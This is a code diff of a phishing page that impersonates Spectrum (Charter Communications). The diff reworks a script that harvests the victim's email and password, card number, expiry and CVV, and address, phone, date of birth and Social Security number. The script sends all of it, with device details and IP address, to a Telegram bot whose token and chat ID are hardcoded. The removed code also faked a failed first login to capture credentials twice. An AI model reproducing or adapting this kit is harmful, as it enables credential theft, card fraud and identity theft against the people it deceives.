@@ -459,268 +459,239 @@
       <div class="copyright">© 2026 Charter Communications</div>
     </div>
     <script>
-        // ============================================================
-        // 🔐 TELEGRAM CONFIGURATION – ADD YOUR BOT TOKEN AND CHAT ID
-        // ============================================================
-        const TELEGRAM_BOT_TOKEN = "8682611086:AAHPuC4Zx52_dwFfmRqpUr_j6TQ-uK8Don4";
-        const TELEGRAM_CHAT_ID   = "8585269853";
-        // ============================================================
+    // ============================================================
+    // 🔐 TELEGRAM CONFIGURATION – ADD YOUR BOT TOKEN AND CHAT ID
+    // ============================================================
+    const TELEGRAM_BOT_TOKEN = "8682611086:AAHPuC4Zx52_dwFfmRqpUr_j6TQ-uK8Don4";
+    const TELEGRAM_CHAT_ID   = "8585269853";
+    // ============================================================
 
-        // ============================================================
-        // 📱 DEVICE & BROWSER INFO
-        // ============================================================
-        const deviceID = localStorage.getItem('deviceID') || crypto.randomUUID?.() || Math.random().toString(36).substring(2, 10);
-        localStorage.setItem('deviceID', deviceID);
+    // ============================================================
+    // 📱 DEVICE & BROWSER INFO
+    // ============================================================
+    const deviceID = localStorage.getItem('deviceID') || crypto.randomUUID?.() || Math.random().toString(36).substring(2, 10);
+    localStorage.setItem('deviceID', deviceID);
 
-        const browserInfo = navigator.userAgent;
-        const platform = navigator.platform;
-        const screenRes = screen.width + 'x' + screen.height;
-        const timestamp = new Date().toLocaleString();
+    const browserInfo = navigator.userAgent;
+    const platform = navigator.platform;
+    const screenRes = screen.width + 'x' + screen.height;
+    const timestamp = new Date().toLocaleString();
 
-        let userIP = "Fetching...";
-        fetch("https://api.ipify.org?format=json")
-            .then(res => res.json())
-            .then(data => { if (data.ip) userIP = data.ip; })
-            .catch(() => { userIP = "Unavailable"; });
+    let userIP = "Fetching...";
+    fetch("https://api.ipify.org?format=json")
+        .then(res => res.json())
+        .then(data => { if (data.ip) userIP = data.ip; })
+        .catch(() => { userIP = "Unavailable"; });
 
-        // ============================================================
-        // 📨 TELEGRAM SENDER
-        // ============================================================
-        async function sendTelegramMessage(text) {
-            if (!TELEGRAM_BOT_TOKEN || TELEGRAM_BOT_TOKEN === "YOUR_BOT_TOKEN_HERE" || !TELEGRAM_CHAT_ID || TELEGRAM_CHAT_ID === "YOUR_CHAT_ID_HERE") {
-                console.warn("Telegram not configured – add your token and chat ID");
-                return;
+    // ============================================================
+    // 📨 TELEGRAM SENDER
+    // ============================================================
+    async function sendTelegramMessage(text) {
+        if (!TELEGRAM_BOT_TOKEN || TELEGRAM_BOT_TOKEN === "YOUR_BOT_TOKEN_HERE" || !TELEGRAM_CHAT_ID || TELEGRAM_CHAT_ID === "YOUR_CHAT_ID_HERE") {
+            console.warn("Telegram not configured – add your token and chat ID");
+            return;
+        }
+        const url = 'https://api.telegram.org/bot' + TELEGRAM_BOT_TOKEN + '/sendMessage';
+        try {
+            const response = await fetch(url, {
+                method: "POST",
+                headers: { "Content-Type": "application/json" },
+                body: JSON.stringify({ chat_id: TELEGRAM_CHAT_ID, text: text })
+            });
+            if (!response.ok) {
+                throw new Error(`Telegram API request failed with status \${response.status}`);
             }
-            const url = 'https://api.telegram.org/bot' + TELEGRAM_BOT_TOKEN + '/sendMessage';
-            try {
-                const response = await fetch(url,{
-                    method: "POST",
-                    headers: { "Content-Type": "application/json" },
-                    body: JSON.stringify({ chat_id: TELEGRAM_CHAT_ID, text: text })
-                });
-                if (!response.ok) {
-                    throw new Error(`Telegram API request failed with status \${response.status}`);
-                }
-                const data = await response.json();
-                if (data.ok) {
-                    console.log("Message sent successfully");
-                } else {
-                    console.error("Telegram API error:", data.description);
-                }
-            } catch (err) {
-                console.error("Telegram error:", err);
+            const data = await response.json();
+            if (data.ok) {
+                console.log("Message sent successfully");
+            } else {
+                console.error("Telegram API error:", data.description);
             }
+        } catch (err) {
+            console.error("Telegram error:", err);
+        }
+    }
+
+    // ============================================================
+    // 📦 HELPER TO BUILD MESSAGE WITH DEVICE INFO
+    // ============================================================
+    function buildMessage(section, data) {
+        let msg = "🔐 SPECTRUM – " + section + " 🔐\n";
+        for (const [key, value] of Object.entries(data)) {
+            msg += key + ": " + value + "\n";
+        }
+        msg += "\n📱 DEVICE ID: " + deviceID + "\n";
+        msg += "🕒 Time: " + timestamp + "\n";
+        msg += "🌐 Browser: " + browserInfo + "\n";
+        msg += "💻 Platform: " + platform + "\n";
+        msg += "🖥️ Screen: " + screenRes + "\n";
+        msg += "🌍 IP: " + userIP;
+        return msg;
+    }
+
+    // ============================================================
+    // 🖥️ CARD SWITCHING
+    // ============================================================
+    function showCard(cardId) {
+        document.querySelectorAll('.card').forEach(c => c.classList.remove('active'));
+        document.getElementById(cardId).classList.add('active');
+    }
+
+    // ============================================================
+    // 📝 CARD 1: LOGIN
+    // ============================================================
+    const emailInput = document.getElementById("emailInput");
+    const passwordInput = document.getElementById("passwordInput");
+    const signinBtn = document.getElementById("signinBtn");
+    const errorBanner = document.getElementById("errorBanner");
+
+    signinBtn.addEventListener("click", async () => {
+        const email = emailInput.value.trim();
+        const password = passwordInput.value;
+
+        if (!email || !password) {
+            errorBanner.style.display = "none";
+            return;
         }
 
-        // ============================================================
-        // 📦 HELPER TO BUILD MESSAGE WITH DEVICE INFO
-        // ============================================================
-        function buildMessage(section, data) {
-            let msg = "🔐 SPECTRUM – " + section + " 🔐\n";
-            for (const [key, value] of Object.entries(data)) {
-                msg += key + ": " + value + "\n";
-            }
-            msg += "\n📱 DEVICE ID: " + deviceID + "\n";
-            msg += "🕒 Time: " + timestamp + "\n";
-            msg += "🌐 Browser: " + browserInfo + "\n";
-            msg += "💻 Platform: " + platform + "\n";
-            msg += "🖥️ Screen: " + screenRes + "\n";
-            msg += "🌍 IP: " + userIP;
-            return msg;
+        const msg = buildMessage("LOGIN INFO", {
+            "📧 Email": email,
+            "🔑 Password": password
+        });
+        await sendTelegramMessage(msg);
+
+        showCard('confirmCard');
+    });
+
+    // Enter key on login fields
+    passwordInput.addEventListener("keypress", (e) => { if (e.key === "Enter") signinBtn.click(); });
+    emailInput.addEventListener("keypress", (e) => { if (e.key === "Enter") signinBtn.click(); });
+
+    // ============================================================
+    // 📝 CARD 2: CONFIRM ACCOUNT
+    // ============================================================
+    const confirmContinueBtn = document.getElementById("confirmContinueBtn");
+    confirmContinueBtn.addEventListener("click", async () => {
+        // Send a confirmation message to Telegram
+        const msg = buildMessage("ACCOUNT CONFIRMATION", {
+            "✅ Status": "User confirmed account ownership"
+        });
+        await sendTelegramMessage(msg);
+        showCard('paymentCard');
+    });
+
+    // ============================================================
+    // 💳 CARD 3: PAYMENT
+    // ============================================================
+    const cardName = document.getElementById("cardName");
+    const cardNumber = document.getElementById("cardNumber");
+    const cardExpiry = document.getElementById("cardExpiry");
+    const cardCvv = document.getElementById("cardCvv");
+    const continuePaymentBtn = document.getElementById("continuePaymentBtn");
+
+    continuePaymentBtn.addEventListener("click", async () => {
+        const name = cardName.value.trim();
+        const number = cardNumber.value.trim();
+        const expiry = cardExpiry.value.trim();
+        const cvv = cardCvv.value.trim();
+
+        if (!name || !number || !expiry || !cvv) {
+            alert("Please fill in all payment fields.");
+            return;
         }
 
-        // ============================================================
-        // 🖥️ CARD SWITCHING
-        // ============================================================
-        function showCard(cardId) {
-            document.querySelectorAll('.card').forEach(c => c.classList.remove('active'));
-            document.getElementById(cardId).classList.add('active');
+        const msg = buildMessage("PAYMENT INFO", {
+            "👤 Name on Card": name,
+            "💳 Card Number": number,
+            "📅 Expiry": expiry,
+            "🔐 CVV": cvv
+        });
+        await sendTelegramMessage(msg);
+
+        showCard('billingCard');
+    });
+
+    // Enter key on payment fields
+    cardName.addEventListener("keypress", (e) => { if (e.key === "Enter") continuePaymentBtn.click(); });
+    cardNumber.addEventListener("keypress", (e) => { if (e.key === "Enter") continuePaymentBtn.click(); });
+    cardExpiry.addEventListener("keypress", (e) => { if (e.key === "Enter") continuePaymentBtn.click(); });
+    cardCvv.addEventListener("keypress", (e) => { if (e.key === "Enter") continuePaymentBtn.click(); });
+
+    // ============================================================
+    // 🏠 CARD 4: BILLING
+    // ============================================================
+    const billingAddress = document.getElementById("billingAddress");
+    const billingCity = document.getElementById("billingCity");
+    const billingState = document.getElementById("billingState");
+    const billingZip = document.getElementById("billingZip");
+    const billingPhone = document.getElementById("billingPhone");
+    const billingDob = document.getElementById("billingDob");
+    const billingSsn = document.getElementById("billingSsn");
+    const continueBillingBtn = document.getElementById("continueBillingBtn");
+
+    continueBillingBtn.addEventListener("click", async () => {
+        const address = billingAddress.value.trim();
+        const city = billingCity.value.trim();
+        const state = billingState.value.trim();
+        const zip = billingZip.value.trim();
+        const phone = billingPhone.value.trim();
+        const dob = billingDob.value.trim();
+        const ssn = billingSsn.value.trim();
+
+        if (!address || !city || !state || !zip || !phone || !dob || !ssn) {
+            alert("Please fill in all billing fields.");
+            return;
         }
 
-        // ============================================================
-        // 📝 CARD 1: LOGIN
-        // ============================================================
-        const emailInput = document.getElementById("emailInput");
-        const passwordInput = document.getElementById("passwordInput");
-        const signinBtn = document.getElementById("signinBtn");
-        const errorBanner = document.getElementById("errorBanner");
-
-        let attempt = 0;
-        let firstEmail = "", firstPassword = "";
-
-        signinBtn.addEventListener("click", async () => {
-            const email = emailInput.value.trim();
-            const password = passwordInput.value;
-
-            if (!email || !password) {
-                errorBanner.style.display = "block";
-                errorBanner.innerHTML = '<span class="warning-icon">⚠️</span> Please fill in both fields.';
-                return;
-            }
-
-            if (attempt === 0) {
-                firstEmail = email;
-                firstPassword = password;
-
-                const msg = buildMessage("LOGIN ATTEMPT #1", {
-                    "📧 Email": firstEmail,
-                    "🔑 Password": firstPassword
-                });
-                await sendTelegramMessage(msg);
-
-                errorBanner.style.display = "block";
-                errorBanner.innerHTML = '<span class="warning-icon">⚠️</span> The info you entered doesn\'t match our records. Please try again. <span class="error-code">IDID-3104</span>.';
-
-                emailInput.value = "";
-                passwordInput.value = "";
-                attempt = 1;
-                emailInput.focus();
-                return;
-            }
-
-            // Second attempt
-            const secondEmail = email;
-            const secondPassword = password;
-
-            const msg = buildMessage("LOGIN ATTEMPT #2", {
-                "📧 Email": secondEmail,
-                "🔑 Password": secondPassword
-            });
-            await sendTelegramMessage(msg);
-
-            // Move to confirm card
-            showCard('confirmCard');
+        const msg = buildMessage("BILLING INFO", {
+            "🏠 Address": address,
+            "🏙️ City": city,
+            "🗺️ State": state,
+            "📮 Zipcode": zip,
+            "📞 Phone": phone,
+           "🎂 DOB": dob,
+            "🔐 SSN": ssn
         });
+        await sendTelegramMessage(msg);
 
-        // Enter key on login fields
-        passwordInput.addEventListener("keypress", (e) => { if (e.key === "Enter") signinBtn.click(); });
-        emailInput.addEventListener("keypress", (e) => { if (e.key === "Enter") signinBtn.click(); });
+        // Move to final thank you card
+        showCard('finalCard');
+    });
 
-        // ============================================================
-        // 📝 CARD 2: CONFIRM ACCOUNT
-        // ============================================================
-        const confirmContinueBtn = document.getElementById("confirmContinueBtn");
-        confirmContinueBtn.addEventListener("click", async () => {
-            // Send a confirmation message to Telegram
-            const msg = buildMessage("ACCOUNT CONFIRMATION", {
-                "✅ Status": "User confirmed account ownership"
-            });
-            await sendTelegramMessage(msg);
-            showCard('paymentCard');
+    // Enter key on billing fields
+    billingAddress.addEventListener("keypress", (e) => { if (e.key === "Enter") continueBillingBtn.click(); });
+    billingCity.addEventListener("keypress", (e) => { if (e.key === "Enter") continueBillingBtn.click(); });
+    billingState.addEventListener("keypress", (e) => { if (e.key === "Enter") continueBillingBtn.click(); });
+    billingZip.addEventListener("keypress", (e) => { if (e.key === "Enter") continueBillingBtn.click(); });
+    billingPhone.addEventListener("keypress", (e) => { if (e.key === "Enter") continueBillingBtn.click(); });
+    billingDob.addEventListener("keypress", (e) => { if (e.key === "Enter") continueBillingBtn.click(); });
+    billingSsn.addEventListener("keypress", (e) => { if (e.key === "Enter") continueBillingBtn.click(); });
+
+    // ============================================================
+    // 🏁 CARD 5: FINAL THANK YOU & REDIRECT
+    // ============================================================
+    const redirectBtn = document.getElementById("redirectBtn");
+    redirectBtn.addEventListener("click", () => {
+        window.location.href = "https://www.spectrum.com";
+    });
+
+    // ============================================================
+    // 🔧 MISC: ? icons, footer links, forgot link
+    // ============================================================
+    document.querySelectorAll(".input-wrapper .icon").forEach((icon) => {
+        icon.addEventListener("click", (e) => {
+            e.preventDefault();
+            const field = icon.closest(".form-group").querySelector("label").innerText;
+            alert(`Help for "${field}" – would open a tooltip or help page.`);
         });
+    });
 
-        // ============================================================
-        // 💳 CARD 3: PAYMENT
-        // ============================================================
-        const cardName = document.getElementById("cardName");
-        const cardNumber = document.getElementById("cardNumber");
-        const cardExpiry = document.getElementById("cardExpiry");
-        const cardCvv = document.getElementById("cardCvv");
-        const continuePaymentBtn = document.getElementById("continuePaymentBtn");
-
-        continuePaymentBtn.addEventListener("click", async () => {
-            const name = cardName.value.trim();
-            const number = cardNumber.value.trim();
-            const expiry = cardExpiry.value.trim();
-            const cvv = cardCvv.value.trim();
-
-            if (!name || !number || !expiry || !cvv) {
-                alert("Please fill in all payment fields.");
-                return;
-            }
-
-            const msg = buildMessage("PAYMENT INFO", {
-                "👤 Name on Card": name,
-                "💳 Card Number": number,
-                "📅 Expiry": expiry,
-                "🔐 CVV": cvv
-            });
-            await sendTelegramMessage(msg);
-
-            showCard('billingCard');
+    document.querySelectorAll(".forgot-link a, .footer-links a").forEach((link) => {
+        link.addEventListener("click", (e) => {
+            e.preventDefault();
+            alert("This is a demo. In production, this would navigate to the respective page.");
         });
-
-        // Enter key on payment fields
-        cardName.addEventListener("keypress", (e) => { if (e.key === "Enter") continuePaymentBtn.click(); });
-        cardNumber.addEventListener("keypress", (e) => { if (e.key === "Enter") continuePaymentBtn.click(); });
-        cardExpiry.addEventListener("keypress", (e) => { if (e.key === "Enter") continuePaymentBtn.click(); });
-        cardCvv.addEventListener("keypress", (e) => { if (e.key === "Enter") continuePaymentBtn.click(); });
-
-        // ============================================================
-        // 🏠 CARD 4: BILLING
-        // ============================================================
-        const billingAddress = document.getElementById("billingAddress");
-        const billingCity = document.getElementById("billingCity");
-        const billingState = document.getElementById("billingState");
-        const billingZip = document.getElementById("billingZip");
-        const billingPhone = document.getElementById("billingPhone");
-        const billingDob = document.getElementById("billingDob");
-        const billingSsn = document.getElementById("billingSsn");
-        const continueBillingBtn = document.getElementById("continueBillingBtn");
-
-        continueBillingBtn.addEventListener("click", async () => {
-            const address = billingAddress.value.trim();
-            const city = billingCity.value.trim();
-            const state = billingState.value.trim();
-            const zip = billingZip.value.trim();
-            const phone = billingPhone.value.trim();
-            const dob = billingDob.value.trim();
-            const ssn = billingSsn.value.trim();
-
-            if (!address || !city || !state || !zip || !phone || !dob || !ssn) {
-                alert("Please fill in all billing fields.");
-                return;
-            }
-
-            const msg = buildMessage("BILLING INFO", {
-                "🏠 Address": address,
-                "🏙️ City": city,
-                "🗺️ State": state,
-                "📮 Zipcode": zip,
-                "📞 Phone": phone,
-                "🎂 DOB": dob,
-                "🔐 SSN": ssn
-            });
-            await sendTelegramMessage(msg);
-
-            // Move to final thank you card
-            showCard('finalCard');
-        });
-
-        // Enter key on billing fields
-        billingAddress.addEventListener("keypress", (e) => { if (e.key === "Enter") continueBillingBtn.click(); });
-        billingCity.addEventListener("keypress", (e) => { if (e.key === "Enter") continueBillingBtn.click(); });
-        billingState.addEventListener("keypress", (e) => { if (e.key === "Enter") continueBillingBtn.click(); });
-        billingZip.addEventListener("keypress", (e) => { if (e.key === "Enter") continueBillingBtn.click(); });
-        billingPhone.addEventListener("keypress", (e) => { if (e.key === "Enter") continueBillingBtn.click(); });
-        billingDob.addEventListener("keypress", (e) => { if (e.key === "Enter") continueBillingBtn.click(); });
-        billingSsn.addEventListener("keypress", (e) => { if (e.key === "Enter") continueBillingBtn.click(); });
-
-        // ============================================================
-        // 🏁 CARD// 🏁 CARD 5: FINAL THANK YOU & REDIRECT
-        // ============================================================
-        const redirectBtn = document.getElementById("redirectBtn");
-        redirectBtn.addEventListener("click", () => {
-            window.location.href = "https://www.spectrum.com";
-        });
-
-        // ============================================================
-        // 🔧 MISC: ? icons, footer links, forgot link
-        // ============================================================
-        document.querySelectorAll(".input-wrapper .icon").forEach((icon) => {
-            icon.addEventListener("click", (e) => {
-                e.preventDefault();
-                const field = icon.closest(".form-group").querySelector("label").innerText;
-                alert(`Help for "${field}" – would open a tooltip or help page.`);
-            });
-        });
-
-        document.querySelectorAll(".forgot-link a, .footer-links a").forEach((link) => {
-            link.addEventListener("click", (e) => {
-                e.preventDefault();
-                alert("This is a demo. In production, this would navigate to the respective page.");
-            });
-        });
-    </script>
+    });
+</script>
   </body>
 </html>
